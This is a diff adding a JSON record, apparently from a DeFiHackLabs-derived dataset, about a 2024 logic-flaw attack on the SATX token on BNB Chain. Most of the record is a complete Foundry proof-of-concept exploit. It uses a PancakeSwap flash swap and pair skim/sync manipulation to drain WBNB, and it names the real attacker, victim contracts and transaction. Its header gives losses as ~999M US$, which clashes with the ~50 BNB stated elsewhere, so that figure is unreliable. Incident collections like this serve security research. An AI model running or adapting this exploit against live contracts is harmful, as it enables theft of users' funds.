@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240416_satx",
+  "slug": "satx_logicflaw",
+  "vuln_type": "Logic Flaw",
+  "protocol_name": "SATX",
+  "attack_date": "2024-04-16",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "SATX - Logic Flaw - Lost: ~ 50 BNB - Lost: ~ 50 BNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : ~999M US$\n// Attacker : 0xBEF24B94C205999ea17d2ae4941cE849C9114bfd\n// Attack Contract : 0x9C63d6328C8e989c99b8e01DE6825e998778B103\n// Vulnerable Contract : 0xFd80a436dA2F4f4C42a5dBFA397064CfEB7D9508\n// Attack Tx : https://bscscan.com/tx/0x7e02ee7242a672fb84458d12198fae4122d7029ba64f3673e7800d811a8de93f\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xfd80a436da2f4f4c42a5dbfa397064cfeb7d9508#code\n\ncontract ContractTest is Test {\n    address public attacker = address(this);\n    IERC20 constant SATX = IERC20(0xFd80a436dA2F4f4C42a5dBFA397064CfEB7D9508);\n    IWBNB constant WBNB = IWBNB(payable(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c));\n    IPancakePair pair_WBNB_SATX = IPancakePair(0x927d7adF1Bcee0Fa1da868d2d43417Ca7c6577D4);\n    IPancakePair pair_WBNB_CAKE = IPancakePair(0x0eD7e52944161450477ee417DE9Cd3a859b14fD0);\n    IPancakeRouter router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 37_914_434 - 1);\n        vm.label(address(SATX), \"SATX\");\n        vm.label(address(WBNB), \"WBNB\");\n        vm.label(address(router), \"PancakeSwap Router\");\n        vm.label(address(pair_WBNB_SATX), \"pair_WBNB_SATX\");\n        vm.label(address(pair_WBNB_CAKE), \"pair_WBNB_CAKE\");\n    }\n\n    function approveAll() public {\n        SATX.approve(address(router), type(uint256).max);\n        WBNB.approve(address(router), type(uint256).max);\n    }\n\n    function testExploit() public {\n        deal(attacker, 0.900000001 ether);\n        WBNB.deposit{value: 0.9 ether}();\n        approveAll();\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(SATX);\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            1_000_000_000_000_000, 0, path, attacker, type(uint256).max\n        );\n        uint256 SATX_amount = SATX.balanceOf(attacker);\n        router.addLiquidity(\n            address(WBNB), address(SATX), 1_000_000_000_000_000, SATX_amount, 0, 0, attacker, type(uint256).max\n        );\n        pair_WBNB_CAKE.swap(0, 60_000_000_000_000_000_000, attacker, bytes(\"1\"));\n\n        uint256 WBNB_amount = WBNB.balanceOf(attacker);\n        WBNB.withdraw(WBNB_amount);\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        if (msg.sender == address(pair_WBNB_CAKE)) {\n            uint256 SATX_amount = SATX.balanceOf(address(pair_WBNB_SATX));\n            pair_WBNB_SATX.swap(100_000_000_000_000, SATX_amount / 2, attacker, data);\n\n            uint256 SATX_amount_1 = SATX.balanceOf(attacker);\n            SATX.transfer(address(pair_WBNB_SATX), SATX_amount_1);\n            pair_WBNB_SATX.skim(attacker);\n            pair_WBNB_SATX.sync();\n            WBNB.transfer(address(pair_WBNB_SATX), 100_000_000_000_000);\n            uint256 SATX_amount_2 = SATX.balanceOf(attacker);\n            address[] memory path = new address[](2);\n            path[0] = address(SATX);\n            path[1] = address(WBNB);\n            router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n                SATX_amount_2, 0, path, attacker, type(uint256).max\n            );\n            WBNB.transfer(address(pair_WBNB_CAKE), 60_150_600_000_000_000_000);\n        } else if (msg.sender == address(pair_WBNB_SATX)) {\n            WBNB.transfer(address(pair_WBNB_SATX), 52_000_000_000_000_000_000);\n        }\n    }\n\n    fallback() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-04/SATX_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~ 50 BNB"
+  }
+}
